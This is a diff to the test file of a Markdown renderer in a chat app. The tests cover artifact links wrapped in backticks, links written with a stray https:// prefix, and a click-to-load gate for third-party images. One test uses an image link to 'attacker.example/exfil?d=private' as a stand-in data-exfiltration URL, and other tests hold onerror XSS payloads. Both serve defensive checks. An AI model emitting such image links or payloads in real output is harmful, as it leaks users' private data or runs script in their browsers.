@@ -22,6 +22,9 @@ vi.mock("@/components/ArtifactMentionPreview", () => ({
   ),
 }))
 const viewArtifactMock = vi.fn()
+/** Wraps text in an inline code span (a backtick is U+0060). */
+const inCode = (text: string) => "\u0060" + text + "\u0060"
+const openArtifactName = new RegExp("Open artifact")
 
 vi.mock("@/hooks/useArtifactViewer", () => ({
   useArtifactViewer: () => ({
@@ -560,6 +563,75 @@ describe("MarkdownRenderer link text formatting", () => {
     expect(viewArtifactMock).toHaveBeenCalledWith("artifact-note")
   })
 
+  // FB-148: models sometimes wrap a Ditto link in backticks or put https://
+  // in front of it. Either way the reader must still be able to open it.
+  it("opens a whole markdown artifact link wrapped in a code span", () => {
+    render(() => (
+      <MarkdownRenderer>
+        {"Here it is: " +
+          inCode("[Trip plan](ditto://artifact/main/trip-plan)")}
+      </MarkdownRenderer>
+    ))
+
+    const button = screen.getByRole("button", {
+      name: "Open artifact: Trip plan",
+    })
+    expect(document.querySelector("code")).toBeNull()
+
+    fireEvent.click(button)
+
+    expect(viewArtifactMock).toHaveBeenCalledWith("trip-plan", "main")
+  })
+
+  it("opens a bare artifact URI wrapped in a code span", () => {
+    render(() => (
+      <MarkdownRenderer>
+        {"Open " + inCode("ditto://artifact/main/trip-plan")}
+      </MarkdownRenderer>
+    ))
+
+    const button = screen.getByRole("button", {
+      name: "Open artifact: Open artifact",
+    })
+    fireEvent.click(button)
+
+    expect(viewArtifactMock).toHaveBeenCalledWith("trip-plan", "main")
+  })
+
+  it("opens an artifact link written with https:// in front of ditto://", () => {
+    render(() => (
+      <MarkdownRenderer>
+        {"[Trip plan](https://ditto://artifact/main/trip-plan)"}
+      </MarkdownRenderer>
+    ))
+
+    expect(screen.queryByRole("link")).toBeNull()
+    fireEvent.click(
+      screen.getByRole("button", { name: "Open artifact: Trip plan" })
+    )
+
+    expect(viewArtifactMock).toHaveBeenCalledWith("trip-plan", "main")
+  })
+
+  it("keeps a templated Ditto link format in a code span as code", () => {
+    const source =
+      "Links look like " + inCode("ditto://artifact/{agentID}/{artifactID}")
+    render(() => <MarkdownRenderer>{source}</MarkdownRenderer>)
+
+    expect(screen.queryByRole("button", { name: openArtifactName })).toBeNull()
+    expect(document.querySelector("code")?.textContent).toBe(
+      "ditto://artifact/{agentID}/{artifactID}"
+    )
+  })
+
+  it("keeps code that merely mentions a Ditto link as code", () => {
+    const source = inCode("fetch('ditto://artifact/main/trip-plan')")
+    render(() => <MarkdownRenderer>{source}</MarkdownRenderer>)
+
+    expect(screen.queryByRole("button", { name: openArtifactName })).toBeNull()
+    expect(document.querySelector("code")).not.toBeNull()
+  })
+
   it("keeps ordinary external links as secure new-tab anchors", () => {
     render(() => (
       <MarkdownRenderer>{"[Ditto](https://www.heyditto.ai/)"}</MarkdownRenderer>
@@ -666,6 +738,32 @@ describe("MarkdownRenderer link text formatting", () => {
 
     const img = document.querySelector("img.markdown-image")
     expect(img).toHaveAttribute("src", "https://cdn.heyditto.ai/pic.png")
+    expect(img).toHaveAttribute("referrerpolicy", "no-referrer")
+  })
+
+  it("defers third-party remote images behind a click-to-load gate (P2-5)", () => {
+    render(() => (
+      <MarkdownRenderer>
+        {"![secret leak](https://attacker.example/exfil?d=private)"}
+      </MarkdownRenderer>
+    ))
+
+    // Must NOT auto-load an <img> for an untrusted third-party host.
+    expect(document.querySelector("img.markdown-image")).toBeNull()
+    const btn = document.querySelector(
+      "button.markdown-load-external-image"
+    ) as HTMLButtonElement | null
+    expect(btn).not.toBeNull()
+    expect(btn?.textContent).toContain("attacker.example")
+
+    // Clicking explicitly swaps in the <img> with no-referrer.
+    fireEvent.click(btn!)
+    const img = document.querySelector("img.markdown-image")
+    expect(img).toHaveAttribute(
+      "src",
+      "https://attacker.example/exfil?d=private"
+    )
+    expect(img).toHaveAttribute("referrerpolicy", "no-referrer")
   })
 
   it("only preserves safe inline emphasis tags in link text", () => {
@@ -744,14 +842,14 @@ describe("MarkdownRenderer attribute escaping", () => {
   it.each([
     [
       "image alt",
-      `![a" onerror="window.__xss=1](https://invalid.invalid/x)`,
+      `![a" onerror="window.__xss=1](https://cdn.heyditto.ai/x)`,
       "img",
       "alt",
       `a" onerror="window.__xss=1`,
     ],
     [
       "image title",
-      `![pic](https://invalid.invalid/x 't" onerror="window.__xss=1')`,
+      `![pic](https://cdn.heyditto.ai/x 't" onerror="window.__xss=1')`,
       "img",
       "title",
       `t" onerror="window.__xss=1`,
@@ -1206,5 +1304,41 @@ describe("MarkdownRenderer block rendering", () => {
       ADD_TAGS: ["semantics", "annotation"],
     })
     expect(renderMarkdownBlocks(source).join("")).toBe(whole)
+  })
+
+  it("renders Ditto links as non-interactive text when disableDittoLinks is true while preserving ordinary links and code copy controls", () => {
+    const source = [
+      "See [Spec](artifact:art-1), [Note](memory:pair-1), [Topic](subject:sub-1),",
+      "[File](ditto-context://artifact/11111111-1111-1111-1111-111111111111), and [Docs](https://example.com).",
+      "",
+      '<div><a href="artifact:art-2">Raw Artifact</a> and <button data-ditto-kind="memory" data-ditto-id="pair-2"><span data-ditto-link-label>Raw Memory</span></button></div>',
+      "",
+      "```ts",
+      "const ok = true",
+      "```",
+    ].join("\n")
+
+    const { container } = render(() => (
+      <MarkdownRenderer disableDittoLinks>{source}</MarkdownRenderer>
+    ))
+
+    expect(container.querySelector(".ditto-link-button")).toBeNull()
+    expect(container.querySelector(".artifact-link-button")).toBeNull()
+    expect(container.querySelector(".memory-link-button")).toBeNull()
+    expect(container.querySelector(".subject-link-button")).toBeNull()
+    expect(container.querySelector('a[href^="artifact:"]')).toBeNull()
+    expect(container.textContent).toContain("Spec")
+    expect(container.textContent).toContain("Note")
+    expect(container.textContent).toContain("Topic")
+    expect(container.textContent).toContain("Attached file")
+    expect(container.textContent).toContain("Raw Artifact")
+    expect(container.textContent).toContain("Raw Memory")
+
+    const externalLink = container.querySelector(
+      'a[href="https://example.com"]'
+    )
+    expect(externalLink).toBeTruthy()
+    expect(externalLink?.textContent).toBe("Docs")
+    expect(container.querySelector(".copy-button")).toBeTruthy()
   })
 })
